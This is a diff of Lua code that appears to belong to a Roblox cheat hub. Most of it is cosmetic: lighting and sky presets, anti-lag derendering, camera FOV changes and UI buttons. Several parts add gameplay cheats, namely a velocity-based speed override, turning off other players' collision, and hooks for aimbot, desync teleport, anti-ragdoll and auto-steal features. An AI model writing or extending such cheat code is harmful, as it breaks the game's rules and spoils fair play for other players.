+        r.AssemblyLinearVelocity = _V3new(lv.X, DROP_ASCEND_SPEED, lv.Z)
+    end)
+end
+
+function executeDropWithToggle(setVisual)
+    if dropActive then return end
+    task.spawn(function()
+        if setVisual then setVisual(true) end
+        runDropBrainrot()
+        while dropActive do task.wait() end
+        task.wait(0.1)
+        if setVisual then setVisual(false) end
+    end)
+end
+
+local function applyAntiLagDerender(obj)
+    pcall(function()
+        if obj:GetAttribute("_AmbitiousHubSky") ~= nil then return end
+        if obj:IsA("Sky") or obj:IsA("Atmosphere") or obj:IsA("Clouds") then return end
+        if skyTheme ~= "Off" and obj.Parent == Lighting then
+            if obj:IsA("BlurEffect") or obj:IsA("SunRaysEffect")
+            or obj:IsA("ColorCorrectionEffect") or obj:IsA("BloomEffect")
+            or obj:IsA("DepthOfFieldEffect") or obj:IsA("BrightnessEffect")
+            or obj:IsA("DitheringEffect") then return end
+        end
+        if obj:IsA("Accessory") or obj:IsA("Hat") then
+            local char = LP.Character
+            if char and obj:IsDescendantOf(char) then return end
+            obj:Destroy()
+        elseif obj:IsA("BasePart") then
+            obj.Material      = Enum.Material.Plastic
+            obj.Reflectance   = 0
+            obj.CastShadow    = false
+            obj.TopSurface    = Enum.SurfaceType.Smooth
+            obj.BottomSurface = Enum.SurfaceType.Smooth
+            obj.FrontSurface  = Enum.SurfaceType.Smooth
+            obj.BackSurface   = Enum.SurfaceType.Smooth
+            obj.LeftSurface   = Enum.SurfaceType.Smooth
+            obj.RightSurface  = Enum.SurfaceType.Smooth
+            for _, child in ipairs(obj:GetChildren()) do
+                if child:IsA("Decal") or child:IsA("Texture") then
+                    child.Transparency = 0.5
+                end
+            end
+        elseif obj:IsA("Decal") or obj:IsA("Texture") then
+            obj.Transparency = 0.5
+        elseif obj:IsA("ParticleEmitter") or obj:IsA("Trail") or obj:IsA("Beam")
+            or obj:IsA("Fire") or obj:IsA("Smoke") or obj:IsA("Sparkles") then
+            obj.Enabled = false
+        elseif obj:IsA("PointLight") or obj:IsA("SpotLight")
+            or obj:IsA("SurfaceLight") then
+            obj.Enabled = false
+        elseif obj:IsA("SelectionBox") and obj.Name ~= "AmbitiousHubESP" then
+            pcall(function() obj:Destroy() end)
+        end
+    end)
+end
+
+function enableAntiLag()
+    antiLagEnabled           = true
+    removeAccessoriesEnabled = true
+
+    _G._AmbitiousDefLightBrightness = _G._AmbitiousDefLightBrightness or Lighting.Brightness
+    _G._AmbitiousDefLightClock      = _G._AmbitiousDefLightClock      or Lighting.ClockTime
+    _G._AmbitiousDefLightAmbient    = _G._AmbitiousDefLightAmbient    or Lighting.OutdoorAmbient
+
+    pcall(function()
+        settings().Rendering.QualityLevel        = 1
+        settings().Rendering.MeshPartDetailLevel = Enum.MeshPartDetailLevel.Disabled
+    end)
+
+    if skyTheme == "Off" then
+        Lighting.GlobalShadows            = false
+        Lighting.FogEnd                   = 1e10
+        Lighting.FogStart                 = 0
+        Lighting.Brightness               = 1
+        Lighting.EnvironmentDiffuseScale  = 0
+        Lighting.EnvironmentSpecularScale = 0
+        Lighting.ShadowSoftness           = 0
+        Lighting.ExposureCompensation     = 0
+        pcall(function() Lighting.Technology = Enum.Technology.Compatibility end)
+
+        for _, e in pairs(Lighting:GetChildren()) do
+            pcall(function()
+                if e:GetAttribute("_AmbitiousVivid") then return end
+                if e:IsA("BlurEffect") or e:IsA("SunRaysEffect")
+                or e:IsA("ColorCorrectionEffect") or e:IsA("BloomEffect")
+                or e:IsA("DepthOfFieldEffect") or e:IsA("BrightnessEffect")
+                or e:IsA("DitheringEffect") then
+                    e.Enabled = false
+                end
+            end)
+        end
+    end
+
+    for _, obj in ipairs(workspace:GetDescendants()) do
+        applyAntiLagDerender(obj)
+    end
+
+    for _, descendant in pairs(workspace:GetDescendants()) do
+        pcall(function()
+            if descendant:IsA("ParticleEmitter") then
+                descendant.Enabled = false
+            elseif descendant:IsA("Decal") then
+                descendant.Transparency = 1
+            elseif descendant:IsA("BasePart") then
+                local char = LP.Character
+                if char and descendant:IsDescendantOf(char) then return end
+                descendant.Material      = Enum.Material.Plastic
+                descendant.Reflectance   = 0
+                descendant.CastShadow    = false
+                descendant.TopSurface    = Enum.SurfaceType.Smooth
+                descendant.BottomSurface = Enum.SurfaceType.Smooth
+                descendant.FrontSurface  = Enum.SurfaceType.Smooth
+                descendant.BackSurface   = Enum.SurfaceType.Smooth
+                descendant.LeftSurface   = Enum.SurfaceType.Smooth
+                descendant.RightSurface  = Enum.SurfaceType.Smooth
+            end
+        end)
+    end
+
+    pcall(function()
+        workspace.Terrain.WaterWaveSize     = 0
+        workspace.Terrain.WaterWaveSpeed    = 0
+        workspace.Terrain.WaterReflectance  = 0
+        workspace.Terrain.WaterTransparency = 0
+        workspace.Terrain.Decoration        = false
+    end)
+
+    if antiLagDescConn then antiLagDescConn:Disconnect() end
+    antiLagDescConn = workspace.DescendantAdded:Connect(function(obj)
+        if obj:GetAttribute("_AmbitiousHubSky") then return end
+        if obj:IsA("Sky") or obj:IsA("Atmosphere") or obj:IsA("Clouds") then return end
+        if removeAccessoriesEnabled then applyAntiLagDerender(obj) end
+    end)
+end
+
+function disableAntiLag()
+    antiLagEnabled           = false
+    removeAccessoriesEnabled = false
+    if antiLagDescConn then
+        antiLagDescConn:Disconnect()
+        antiLagDescConn = nil
+    end
+    if skyTheme == "Off" then
+        pcall(function()
+            if _G._AmbitiousDefLightBrightness then
+                Lighting.Brightness = _G._AmbitiousDefLightBrightness
+            end
+            if _G._AmbitiousDefLightClock then
+                Lighting.ClockTime = _G._AmbitiousDefLightClock
+            end
+            if _G._AmbitiousDefLightAmbient then
+                Lighting.OutdoorAmbient = _G._AmbitiousDefLightAmbient
+            end
+            Lighting.ExposureCompensation = 0
+            Lighting.GlobalShadows = true
+        end)
+    end
+end
+
+CUSTOM_FOV_BIND = "FictionHubCustomFOV"
+
+function enableCustomFov()
+    local cam = workspace.CurrentCamera
+    if cam and origFOV == nil then origFOV = cam.FieldOfView end
+    fovEnabled = true
+    if cam then
+        pcall(function() cam.FieldOfViewMode = Enum.FieldOfViewMode.Diagonal end)
+        pcall(function() cam.FieldOfView = fovValue end)
+    end
+    if customFovConn then customFovConn:Disconnect(); customFovConn = nil end
+    pcall(function() RunService:UnbindFromRenderStep(CUSTOM_FOV_BIND) end)
+    local prio = 200
+    pcall(function() prio = Enum.RenderPriority.Camera.Value + 10 end)
+    local ok = pcall(function()
+        RunService:BindToRenderStep(CUSTOM_FOV_BIND, prio, function()
+            if not fovEnabled then return end
+            local c = workspace.CurrentCamera
+            if c and c.FieldOfView ~= fovValue then
+                c.FieldOfView = fovValue
+            end
+        end)
+    end)
+    if not ok then
+        customFovConn = RunService.RenderStepped:Connect(function()
+            if not fovEnabled then
+                if customFovConn then customFovConn:Disconnect(); customFovConn = nil end
+                return
+            end
+            local c = workspace.CurrentCamera
+            if c then c.FieldOfView = fovValue end
+        end)
+    end
+end
+
+function disableCustomFov()
+    fovEnabled = false
+    pcall(function() RunService:UnbindFromRenderStep(CUSTOM_FOV_BIND) end)
+    if customFovConn then customFovConn:Disconnect(); customFovConn = nil end
+    local cam = workspace.CurrentCamera
+    if cam then
+        pcall(function() cam.FieldOfViewMode = Enum.FieldOfViewMode.Vertical end)
+        pcall(function() cam.FieldOfView = origFOV or 70 end)
+    end
+end
+
+function applyStretchFOV(val)
+    local cam = workspace.CurrentCamera
+    if cam then pcall(function() cam.FieldOfView = val end) end
+end
+
+function enableStretch()
+    if stretchConn then return end
+    stretchEnabled = true
+    local cam = workspace.CurrentCamera
+    if not cam then return end
+    origFOV = cam.FieldOfView or 70
+    applyStretchFOV(stretchFOV)
+    stretchConn = RunService.RenderStepped:Connect(function()
+        if not stretchEnabled then
+            stretchConn:Disconnect()
+            stretchConn = nil
+            return
+        end
+        local c = workspace.CurrentCamera
+        if c then c.CFrame = c.CFrame * _CFnew(0,0,0,1,0,0,0,0.7,0,0,0,1) end
+    end)
+    if stretchFovConn then stretchFovConn:Disconnect() end
+    stretchFovConn = RunService.RenderStepped:Connect(function()
+        if stretchEnabled then applyStretchFOV(stretchFOV)
+        else stretchFovConn:Disconnect(); stretchFovConn = nil end
+    end)
+end
+
+function disableStretch()
+    stretchEnabled = false
+    if stretchConn then stretchConn:Disconnect(); stretchConn = nil end
+    if stretchFovConn then stretchFovConn:Disconnect(); stretchFovConn = nil end
+    local cam = workspace.CurrentCamera
+    if cam then pcall(function() cam.FieldOfView = origFOV or 70 end) end
+end
+
+local function saveLightingState()
+    if _originalLighting then return end
+    _originalLighting = {
+        Brightness = Lighting.Brightness,
+        ClockTime = Lighting.ClockTime,
+        OutdoorAmbient = Lighting.OutdoorAmbient,
+        GlobalShadows = Lighting.GlobalShadows,
+        FogEnd = Lighting.FogEnd,
+        FogStart = Lighting.FogStart,
+        FogColor = Lighting.FogColor,
+        Ambient = Lighting.Ambient,
+        ColorCorrection = nil,
+        Bloom = nil,
+    }
+    for _, e in ipairs(Lighting:GetChildren()) do
+        if e:IsA("ColorCorrectionEffect") then
+            _originalLighting.ColorCorrection = {
+                Enabled = e.Enabled,
+                Brightness = e.Brightness,
+                Contrast = e.Contrast,
+                Saturation = e.Saturation,
+                TintColor = e.TintColor,
+            }
+        elseif e:IsA("BloomEffect") then
+            _originalLighting.Bloom = {
+                Enabled = e.Enabled,
+                Intensity = e.Intensity,
+                Size = e.Size,
+                Threshold = e.Threshold,
+            }
+        end
+    end
+end
+
+local function restoreLightingState()
+    if not _originalLighting then return end
+    local old = _originalLighting
+    Lighting.Brightness = old.Brightness
+    Lighting.ClockTime = old.ClockTime
+    Lighting.OutdoorAmbient = old.OutdoorAmbient
+    Lighting.GlobalShadows = old.GlobalShadows
+    Lighting.FogEnd = old.FogEnd
+    Lighting.FogStart = old.FogStart
+    Lighting.FogColor = old.FogColor
+    Lighting.Ambient = old.Ambient
+    if old.ColorCorrection then
+        local cc = Lighting:FindFirstChildOfClass("ColorCorrectionEffect")
+        if cc then
+            cc.Enabled = old.ColorCorrection.Enabled
+            cc.Brightness = old.ColorCorrection.Brightness
+            cc.Contrast = old.ColorCorrection.Contrast
+            cc.Saturation = old.ColorCorrection.Saturation
+            cc.TintColor = old.ColorCorrection.TintColor
+        end
+    end
+    if old.Bloom then
+        local bloom = Lighting:FindFirstChildOfClass("BloomEffect")
+        if bloom then
+            bloom.Enabled = old.Bloom.Enabled
+            bloom.Intensity = old.Bloom.Intensity
+            bloom.Size = old.Bloom.Size
+            bloom.Threshold = old.Bloom.Threshold
+        end
+    end
+end
+
+SKY_PRESETS_LIST = {"Off","Night","Aurora","Sunset","Galaxy","Cyber","Sakura","Pink Night","Blood Moon","Emerald Dawn","Volcanic","Arctic","Midnight Ocean","Vaporwave","Toxic","Solar Eclipse","Hellscape","Heaven","Storm","Sunrise","Deep Space","Lavender Dream","Inferno","Mint Sky"}
+
+SKY_PRESETS = {
+    ["Off"]={kind="off"},
+    ["Night"]={clock=22,brightness=2,ambient={110,100,130},outAmb={120,110,140},sky={stars=4000,moon=18,sun=0,moonTex=true},atm={dens=0.45,color={120,60,180},decay={60,20,100},glare=0.5,haze=1.2}},
+    ["Aurora"]={clock=14,brightness=3,ambient={150,120,150},outAmb={160,130,150},atm={dens=0.55,color={255,80,200},decay={255,20,150},glare=2.5,haze=3},clouds={cover=0.7,dens=0.7,color={255,240,250}}},
+    ["Sunset"]={clock=17.2,brightness=2.5,ambient={170,120,100},outAmb={180,130,110},sky={stars=0,sun=25,moon=0},atm={dens=0.5,color={255,130,60},decay={255,80,30},glare=2,haze=2.5},clouds={cover=0.55,dens=0.55,color={255,200,140}}},
+    ["Galaxy"]={clock=0,brightness=1.5,ambient={70,60,100},outAmb={80,70,110},sky={stars=10000,moon=30,sun=0},atm={dens=0.15,color={40,20,80},decay={20,10,50},glare=0.3,haze=0.5}},
+    ["Cyber"]={clock=21,brightness=2.2,ambient={90,130,170},outAmb={100,140,180},sky={stars=2000,moon=12},atm={dens=0.4,color={0,200,255},decay={150,0,255},glare=2,haze=2},clouds={cover=0.4,dens=0.6,color={100,200,255}}},
+    ["Sakura"]={clock=11,brightness=3.5,ambient={170,150,160},outAmb={180,160,170},sky={sun=8},atm={dens=0.3,color={255,200,220},decay={255,170,200},glare=1,haze=1.5},clouds={cover=0.6,dens=0.4,color={255,250,252}}},
+    ["Pink Night"]={clock=23,brightness=2.2,ambient={120,60,110},outAmb={140,70,120},sky={stars=5000,moon=22,sun=0,moonTex=true},atm={dens=0.5,color={255,80,180},decay={140,30,100},glare=0.7,haze=1.4},clouds={cover=0.3,dens=0.5,color={180,90,150}}},
+    ["Blood Moon"]={clock=22.5,brightness=1.8,ambient={130,70,70},outAmb={150,80,80},sky={stars=1500,moon=28,sun=0,moonTex=true},atm={dens=0.45,color={220,80,80},decay={120,40,40},glare=1.0,haze=1.5},clouds={cover=0.45,dens=0.55,color={120,60,60}}},
+    ["Emerald Dawn"]={clock=6.5,brightness=2.8,ambient={130,170,140},outAmb={140,180,150},sky={sun=18,moon=0,stars=0},atm={dens=0.4,color={80,200,140},decay={40,150,90},glare=1.8,haze=2.2},clouds={cover=0.5,dens=0.5,color={200,255,220}}},
+    ["Volcanic"]={clock=19,brightness=2.2,ambient={180,110,80},outAmb={200,120,90},sky={stars=200,sun=12,moon=0},atm={dens=0.55,color={255,110,60},decay={180,70,40},glare=2.0,haze=2.2},clouds={cover=0.65,dens=0.7,color={120,70,50}}},
+    ["Arctic"]={clock=9,brightness=3.2,ambient={200,220,235},outAmb={210,230,245},sky={sun=10,stars=0,moon=0},atm={dens=0.3,color={180,220,255},decay={140,200,240},glare=1.5,haze=1.8},clouds={cover=0.7,dens=0.6,color={250,253,255}}},
+    ["Midnight Ocean"]={clock=1.5,brightness=1.7,ambient={60,90,130},outAmb={70,100,140},sky={stars=6000,moon=24,sun=0,moonTex=true},atm={dens=0.5,color={20,60,140},decay={10,30,90},glare=0.6,haze=1.5}},
+    ["Vaporwave"]={clock=19.5,brightness=2.4,ambient={180,120,200},outAmb={190,130,210},sky={stars=1000,moon=14},atm={dens=0.45,color={255,100,220},decay={120,60,255},glare=2.2,haze=2.4},clouds={cover=0.55,dens=0.55,color={200,150,255}}},
+    ["Toxic"]={clock=13,brightness=2.5,ambient={140,180,80},outAmb={150,190,90},atm={dens=0.45,color={100,220,40},decay={60,150,20},glare=1.5,haze=1.8},clouds={cover=0.55,dens=0.55,color={180,255,120}}},
+    ["Solar Eclipse"]={clock=12,brightness=1.2,ambient={70,60,80},outAmb={80,70,90},sky={stars=3500,sun=22,moon=0},atm={dens=0.4,color={255,180,90},decay={50,40,60},glare=2.0,haze=1.5}},
+    ["Hellscape"]={clock=18,brightness=2.2,ambient={200,100,80},outAmb={220,110,90},sky={stars=100,sun=30,moon=0},atm={dens=0.6,color={255,90,60},decay={140,50,40},glare=2.2,haze=2.4},clouds={cover=0.8,dens=0.8,color={90,50,40}}},
+    ["Heaven"]={clock=12,brightness=4,ambient={240,235,210},outAmb={250,245,220},sky={sun=16,moon=0,stars=0},atm={dens=0.25,color={255,250,220},decay={255,240,200},glare=3,haze=1.5},clouds={cover=0.85,dens=0.5,color={255,255,255}}},
+    ["Storm"]={clock=15,brightness=1.6,ambient={105,105,125},outAmb={115,115,135},sky={stars=0,sun=6,moon=0},atm={dens=0.55,color={90,100,130},decay={55,65,90},glare=0.5,haze=2.2},clouds={cover=0.85,dens=0.75,color={70,75,90}}},
+    ["Sunrise"]={clock=6.2,brightness=2.8,ambient={220,180,130},outAmb={230,190,140},sky={sun=22,stars=0,moon=0},atm={dens=0.45,color={255,180,100},decay={255,140,80},glare=2.4,haze=2.2},clouds={cover=0.4,dens=0.4,color={255,220,180}}},
+    ["Deep Space"]={clock=0,brightness=1,ambient={30,25,50},outAmb={40,35,60},sky={stars=15000,moon=0,sun=0},atm={dens=0.08,color={15,5,40},decay={5,0,20},glare=0.2,haze=0.3}},
+    ["Lavender Dream"]={clock=18.5,brightness=2.6,ambient={180,160,220},outAmb={190,170,230},sky={stars=800,moon=16,sun=0},atm={dens=0.4,color={200,160,255},decay={160,120,220},glare=1.4,haze=1.8},clouds={cover=0.55,dens=0.5,color={220,200,255}}},
+    ["Inferno"]={clock=17.5,brightness=2.4,ambient={220,140,90},outAmb={235,150,100},sky={sun=26,moon=0,stars=0},atm={dens=0.5,color={255,130,70},decay={200,80,40},glare=2.2,haze=2.2},clouds={cover=0.6,dens=0.6,color={200,110,80}}},
+    ["Mint Sky"]={clock=10,brightness=3.2,ambient={180,230,210},outAmb={190,240,220},sky={sun=10},atm={dens=0.32,color={150,255,210},decay={100,220,180},glare=1.6,haze=1.6},clouds={cover=0.55,dens=0.45,color={240,255,250}}},
+}
+
+local function _vC3(t) return Color3.fromRGB(t[1], t[2], t[3]) end
+
+function _v4mpClearSky()
+    for _, child in ipairs(Lighting:GetChildren()) do
+        if child:GetAttribute("_AdaptDuelsSky") then
+            pcall(function() child:Destroy() end)
+        end
+    end
+    local terrain = workspace:FindFirstChildOfClass("Terrain")
+    if terrain then
+        for _, child in ipairs(terrain:GetChildren()) do
+            if child:GetAttribute("_AdaptDuelsSky") then
+                pcall(function() child:Destroy() end)
+            end
+        end
+    end
+end
+
+function applyCustomSky(mode)
+    _v4mpClearSky()
+    local preset = SKY_PRESETS[mode]
+    if not preset or preset.kind == "off" then
+        Lighting.ClockTime = 14
+        Lighting.Brightness = 2
+        Lighting.OutdoorAmbient = Color3.fromRGB(127,127,127)
+        Lighting.Ambient = Color3.fromRGB(127,127,127)
+        Lighting.FogEnd = 100000
+        Lighting.GlobalShadows = true
+        skyTheme = "Off"
+        return
+    end
+    Lighting.FogStart = 0
+    Lighting.FogEnd = 100000
+    Lighting.FogColor = Color3.fromRGB(200,200,200)
+    Lighting.ColorShift_Top = Color3.fromRGB(0,0,0)
+    Lighting.ColorShift_Bottom = Color3.fromRGB(0,0,0)
+    Lighting.GlobalShadows = true
+    Lighting.ClockTime = preset.clock or 14
+    Lighting.Brightness = preset.brightness or 2
+    if preset.outAmb then Lighting.OutdoorAmbient = _vC3(preset.outAmb) end
+    if preset.ambient then Lighting.Ambient = _vC3(preset.ambient) end
+    if preset.sky then
+        local skyInst = Instance.new("Sky")
+        skyInst:SetAttribute("_AdaptDuelsSky", true)
+        if preset.sky.stars then skyInst.StarCount = preset.sky.stars end
+        if preset.sky.moon then skyInst.MoonAngularSize = preset.sky.moon end
+        if preset.sky.sun then skyInst.SunAngularSize = preset.sky.sun end
+        if preset.sky.moonTex then skyInst.MoonTextureId = "rbxasset://sky/moon.jpg" end
+        skyInst.Parent = Lighting
+    end
+    if preset.atm then
+        local atm = Instance.new("Atmosphere")
+        atm:SetAttribute("_AdaptDuelsSky", true)
+        atm.Density = preset.atm.dens or 0.3
+        atm.Color = _vC3(preset.atm.color)
+        atm.Decay = _vC3(preset.atm.decay)
+        atm.Glare = preset.atm.glare or 1
+        atm.Haze = preset.atm.haze or 1
+        atm.Parent = Lighting
+    end
+    local terrain = workspace:FindFirstChildOfClass("Terrain")
+    if preset.clouds and terrain then
+        local clouds = Instance.new("Clouds")
+        clouds:SetAttribute("_AdaptDuelsSky", true)
+        clouds.Cover = preset.clouds.cover or 0.5
+        clouds.Density = preset.clouds.dens or 0.5
+        clouds.Color = _vC3(preset.clouds.color)
+        clouds.Parent = terrain
+    end
+    skyTheme = mode
+end
+
+local function applyNeonWeather()
+    if not neonWeatherEnabled then
+        restoreLightingState()
+        return
+    end
+    if not _originalLighting then saveLightingState() end
+    Lighting.Brightness = 2.2
+    Lighting.ClockTime = 20
+    Lighting.OutdoorAmbient = Color3.fromRGB(60, 80, 120)
+    Lighting.GlobalShadows = false
+    Lighting.FogEnd = 800
+    Lighting.FogStart = 0
+    Lighting.FogColor = Color3.fromRGB(60, 120, 200)
+    Lighting.Ambient = Color3.fromRGB(60, 90, 140)
+    local cc = Lighting:FindFirstChildOfClass("ColorCorrectionEffect")
+    if not cc then
+        cc = Instance.new("ColorCorrectionEffect")
+        cc.Parent = Lighting
+    end
+    cc.Enabled = true
+    cc.Brightness = 0.1
+    cc.Contrast = 0.08
+    cc.Saturation = 0.08
+    cc.TintColor = Color3.fromRGB(200, 200, 210)
+    local bloom = Lighting:FindFirstChildOfClass("BloomEffect")
+    if not bloom then
+        bloom = Instance.new("BloomEffect")
+        bloom.Parent = Lighting
+    end
+    bloom.Enabled = true
+    bloom.Intensity = 0.4
+    bloom.Size = 20
+    bloom.Threshold = 0.9
+end
+
+function toggleNeonWeather(state)
+    if state == nil then
+        neonWeatherEnabled = not neonWeatherEnabled
+    else
+        neonWeatherEnabled = state
+    end
+    applyNeonWeather()
+    if setNeonWeatherVisual then setNeonWeatherVisual(neonWeatherEnabled) end
+end
+
+function paintFloatingBtn(btnFrame, active)
+    if not btnFrame then return end
+    local bg = btnFrame:FindFirstChild("BtnGrad")
+    local label = btnFrame:FindFirstChild("TextLabel")
+    local stroke = btnFrame:FindFirstChildOfClass("UIStroke")
+    btnFrame.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+
+    if active then
+        if bg then
+            bg.Color = ColorSequence.new({
+                ColorSequenceKeypoint.new(0.00, Color3.fromRGB(255, 255, 255)),
+                ColorSequenceKeypoint.new(0.35, Color3.fromRGB(248, 248, 252)),
+                ColorSequenceKeypoint.new(0.70, Color3.fromRGB(225, 225, 235)),
+                ColorSequenceKeypoint.new(1.00, Color3.fromRGB(195, 195, 208)),
+            })
+        end
+        if label then label.TextColor3 = Color3.fromRGB(15, 15, 18) end
+        if stroke then
+            stroke.Color = Color3.fromRGB(255, 255, 255)
+            stroke.Thickness = 1.8
+            stroke.Transparency = 0.05
+        end
+    else
+        if bg then
+            bg.Color = ColorSequence.new({
+                ColorSequenceKeypoint.new(0.00, Color3.fromRGB(70, 70, 78)),
+                ColorSequenceKeypoint.new(0.35, Color3.fromRGB(28, 28, 34)),
+                ColorSequenceKeypoint.new(0.70, Color3.fromRGB(10, 10, 14)),
+                ColorSequenceKeypoint.new(1.00, Color3.fromRGB(0, 0, 0)),
+            })
+        end
+        if label then label.TextColor3 = Color3.fromRGB(255, 255, 255) end
+        if stroke then
+            stroke.Color = Color3.fromRGB(70, 70, 78)
+            stroke.Thickness = 1
+            stroke.Transparency = 0.45
+        end
+    end
+end
+
+function applyFloatingButtonScale()
+    for _, uiScale in ipairs(_floatingUIScales) do
+        if uiScale and uiScale.Parent then
+            uiScale.Scale = floatingButtonScale
+        end
+    end
+end
+
+local function drag(f)
+    local dn, ds, sp, di = false, nil, nil, nil
+    local endConn = nil
+    local function stopDrag()
+        dn = false
+        di = nil
+        if endConn then
+            endConn:Disconnect()
+            endConn = nil
+        end
+        pcall(saveAllSettings)
+    end
+    f.InputBegan:Connect(function(i)
+        if uiLocked then return end
+        if _isDraggingButton then return end
+        if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then
+            dn = true; ds = i.Position; sp = f.Position
+            if endConn then endConn:Disconnect() end
+            endConn = i.Changed:Connect(function()
+                if i.UserInputState == Enum.UserInputState.End then stopDrag() end
+            end)
+        end
+    end)
+    f.InputEnded:Connect(function(i)
+        if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then
+            stopDrag()
+        end
+    end)
+    UIS.InputEnded:Connect(function(i)
+        if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then
+            stopDrag()
+        end
+    end)
+    f.InputChanged:Connect(function(i)
+        if i.UserInputType == Enum.UserInputType.MouseMovement or i.UserInputType == Enum.UserInputType.Touch then di = i end
+    end)
+    UIS.InputChanged:Connect(function(i)
+        if i == di and dn then
+            if uiLocked then stopDrag(); return end
+            if _isDraggingButton then return end
+            if not ds or not sp then return end
+            local nX = sp.X.Offset + (i.Position.X - ds.X)
+            local nY = sp.Y.Offset + (i.Position.Y - ds.Y)
+            f.Position = UDim2.new(sp.X.Scale, nX, sp.Y.Scale, nY)
+        end
+    end)
+end
+
+function setupMovementAndIndicators(char)
+    if steppedConn then steppedConn:Disconnect(); steppedConn = nil end
+    if movementLoop then movementLoop:Disconnect(); movementLoop = nil end
+
+    local ccAcc = 0
+    steppedConn = RunService.Heartbeat:Connect(function(dt)
+        ccAcc = ccAcc + dt
+        if ccAcc < 0.05 then return end
+        ccAcc = 0
+        local plist = _GetPlayersCached()
+        for i = 1, #plist do
+            local p = plist[i]
+            if p ~= LP then
+                local ch = p.Character
+                if ch then
+                    local parts = ch:GetChildren()
+                    for j = 1, #parts do
+                        local part = parts[j]
+                        if part:IsA("BasePart") and part.CanCollide then
+                            part.CanCollide = false
+                        end
+                    end
+                end
+            end
+        end
+    end)
+
+    movementLoop = RunService.RenderStepped:Connect(function()
+        local char2 = LP.Character
+        if not char2 then return end
+        local hum = char2:FindFirstChildOfClass("Humanoid")
+        local hrp = char2:FindFirstChild("HumanoidRootPart")
+        if not hum or not hrp then return end
+
+        if not autoBatEnabled and not autoLeftEnabled and not autoRightEnabled
+           and not autoBatV2Enabled and not batDesyncTpEnabled
+           and not useCarrySystem then
+            if _isRagdollState(hum) then
+                lastMoveDir = _V3zero
+            else
+                local md = hum.MoveDirection
+                local spd = getActiveMoveSpeed()
+                local dir = nil
+                if md.Magnitude > 0 then
+                    lastMoveDir = md
+                    dir = md
+                elseif lastMoveDir.Magnitude > 0 then
+                    for key in pairs(MOVE_KEYS) do
+                        if UIS:IsKeyDown(key) then dir = lastMoveDir; break end
+                    end
+                end
+                _applyVelocitySpeed(dir, spd, hrp)
+            end
+        end
+
+        if speedLabel then
+            local v = hrp.AssemblyLinearVelocity
+            local s = _sqrt(v.X*v.X + v.Z*v.Z)
+            if s < 0.05 then s = 0 end
+            speedLabel.Text = string.format("%.1f speed", s)
+        end
+    end)
+    setupSpeedIndicator(char)
+    startEnemySpeed()
+end
+
+function toggleLockUI(state)
+    if state == nil then uiLocked = not uiLocked else uiLocked = state end
+    if uiLocked and editModeEnabled then
+        editModeEnabled = false
+        if setEditModeVisual then setEditModeVisual(false) end
+    end
+    if setLockUIVisual then setLockUIVisual(uiLocked) end
+end
+
+function toggleEditMode(state)
+    if state == nil then state = not editModeEnabled end
+    if state and uiLocked then state = false end
+    editModeEnabled = state
+    if setEditModeVisual then setEditModeVisual(state) end
+end
+
+function disableAllAimbots()
+    if autoBatEnabled then
+        disableAutoBat()
+        if autoBatSetVisual then autoBatSetVisual(false) end
+        if mobSetAutoBat then mobSetAutoBat(false) end
+    end
+    if batDesyncTpEnabled then stopBatDesyncTp() end
+    if autoBatV2Enabled then
+        disableBatV2()
+        if autoBatV2SetVisual then autoBatV2SetVisual(false) end
+        if batV2FloatingButton then
+            local btnFrame = batV2FloatingButton:FindFirstChild("Frame")
+            if btnFrame then paintFloatingBtn(btnFrame, false) end
+        end
+    end
+end
+
+function stopAllBackgroundTasks()
+    if movementLoop then movementLoop:Disconnect(); movementLoop = nil end
+    if steppedConn then steppedConn:Disconnect(); steppedConn = nil end
+    stopEnemySpeed()
+    if stretchEnabled then disableStretch() end
+    if stretchConn then stretchConn:Disconnect(); stretchConn = nil end
+    if stretchFovConn then stretchFovConn:Disconnect(); stretchFovConn = nil end
+    if AntiRagdollV1.isRunning() then AntiRagdollV1.stop() end
+    if AntiRagdollV2.Enabled then stopAntiRagdollV2() end
+    if antiDieEnabled then AntiDieModule.stop() end
+    if antiFlingEnabled then AntiFlingShieldModule.stop() end
+    stopBatCounter()
+    stopBatCounterV2()
+    stopMedusaCounter()
+    stopAutoSteal()
+    disableAutoBat()
+    if batDesyncTpEnabled then stopBatDesyncTp() end
+    if autoBatV2Enabled then disableBatV2() end
+    stopAutoLeft()
+    stopAutoRight()
+    if unwalkEnabled and not _tpBatUnwalkForced then stopUnwalk() end
+    if antiLagEnabled then disableAntiLag() end
+    if espEnabled then toggleESP(false) end
+    if dropActive then stopDropBrainrot() end
+    if bodyLockEnabled then stopBodyLock() end
+    _blSuppressCount = 0
+    _blWasEnabled = false
+    if _blRestoreTimer then
+        pcall(task.cancel, _blRestoreTimer)
+        _blRestoreTimer = nil
+    end
+    if _bodyLockConn then
+        _bodyLockConn:Disconnect()
+        _bodyLockConn = nil
+    end
+    for _, t in ipairs(dropConnections) do
+        if type(t) == "thread" then pcall(task.cancel, t)
+        elseif type(t) == "RBXScriptConnection" then pcall(t.Disconnect, t) end
+    end
+    dropConnections = {}
+    dropActive = false
+    alPhase = 1
+    arPhase = 1
+    lastDropTime = 0
+    medusaDebounce = false
+    medusaLastUsed = 0
+end
+
+-- ═══════════════════════════════════════════════════════════════════════════
+-- NO PLAYER COLLISION
+-- ═══════════════════════════════════════════════════════════════════════════
+_G.NoPlayerCollisionState = _G.NoPlayerCollisionState or {}
+
+do
+    local NPC = _G.NoPlayerCollisionState
+    NPC.connections = NPC.connections or {}
+    NPC.parts       = NPC.parts or {}
+    NPC.charConns   = NPC.charConns or {}
+    NPC.running     = NPC.running or false
+
+    local SELF_VERIFY_INTERVAL = 1
+
+    local function isOn() return NPC.running == true end
+
+    local function lockPart(part, killTouch)
+        if not part or not part:IsA("BasePart") then return end
+        if NPC.parts[part] then return end
+        local e = {cc = part.CanCollide, ct = part.CanTouch}
+        NPC.parts[part] = e
+        pcall(function() part.CanCollide = false end)
+        if killTouch then pcall(function() part.CanTouch = false end) end
+        e.conn = part:GetPropertyChangedSignal("CanCollide"):Connect(function()
+            if not isOn() then return end
+            if part.CanCollide then pcall(function() part.CanCollide = false end) end
+        end)
+        e.destroy = part.AncestryChanged:Connect(function()
+            if part:IsDescendantOf(game) then return end
+            if e.conn then pcall(function() e.conn:Disconnect() end) end
+            if e.destroy then pcall(function() e.destroy:Disconnect() end) end
